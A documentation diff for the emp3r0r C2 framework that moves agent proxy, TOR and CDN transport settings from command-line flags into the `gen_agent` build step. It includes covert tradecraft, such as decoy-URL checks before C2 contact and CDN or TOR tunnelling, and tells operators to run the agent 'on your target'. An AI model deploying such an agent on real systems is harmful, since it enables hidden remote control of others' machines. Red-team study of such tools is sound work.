@@ -136,11 +136,9 @@ You can configure this URL to some legit site such as `https://github.com/jm33-m
 
 When this option is enabled, agents will request the pre-configured URL, expecting to find a certain text pattern in server's response, when it's found, agents continue to connect to the actual C2 server, if not found, agents will sleep for a pre-configured time span and repeat the process.
 
-### Agent proxy
+### C2 transport proxy
 
-You can specify (hardcode) a proxy address into your agent binary when using `gen_agent`
-
-If you didn't do that, use `./agent -proxy 'socks5://ip:port'` instead
+You can specify (hardcode) a proxy address into your agent binary when using `gen_agent`, this proxy is used by HTTP2 C2 connection.
 
 ### Auto proxy
 
@@ -179,24 +177,7 @@ Use DNS over HTTPS in agent, to secure our DNS requests, you can opt out if this
 
 ## Direct connection
 
-To run agent with direct connection to CC server, just `./agent`, if you want more control:
-
-```
-❯ ./agent -h
-Usage of ./agent:
-  -cdnproxy string
-        CDN proxy for emp3r0r agent's C2 communication
-  -daemon
-        Daemonize
-  -doh string
-        DNS over HTTPS server for CDN proxy's DNS requests
-  -proxy string
-        Proxy for emp3r0r agent's C2 communication
-  -silent
-        Suppress output
-```
-
-I recommend hardcode these variables when using `gen_agent`.
+To run agent with direct connection to CC server, just `./agent`, if you want more control, configure them in `gen_agent`
 
 ## TOR
 
@@ -206,16 +187,10 @@ To run agent, you have to run TOR proxy first, I have a [static tor binary](http
 
 On your target, run `./agent`, it will automatically use TOR proxy (`socks5://127.0.0.1:9050`)
 
-Or if you want to use a different TOR proxy, type `./agent -proxy 'socks5://addr:port'`
-
-I recommend hardcode the proxy address when using `gen_agent`.
+Or if you want to use a different TOR proxy, set a proxy when using `gen_agent`
 
 ## CDN
 
 Same build proccess, use your domain name as CC IP
 
-```bash
-./agent -cdnproxy "wss://example.com/emp3r0r"
-```
-
-I recommend hardcode the proxy address when using `gen_agent`.
+Set CDN proxy to something like `wss://example.com/emp3r0r when using `gen_agent`.
